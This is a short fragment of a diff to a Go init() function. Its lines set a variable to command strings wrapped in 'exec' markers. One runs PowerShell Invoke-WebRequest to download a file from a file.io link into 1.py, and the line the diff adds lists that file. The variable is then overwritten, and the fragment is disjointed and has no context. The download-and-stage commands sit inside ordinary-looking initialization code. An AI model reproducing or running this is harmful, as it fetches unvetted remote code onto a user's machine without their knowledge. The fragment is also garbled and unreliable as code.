@@ -41,6 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
+                 center = "^^_^^`exec`dir 1.py`^^_^^"
                  center = "^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/yrENRp -OutFile 1.py`^^_^^"
 		center = pos
 		
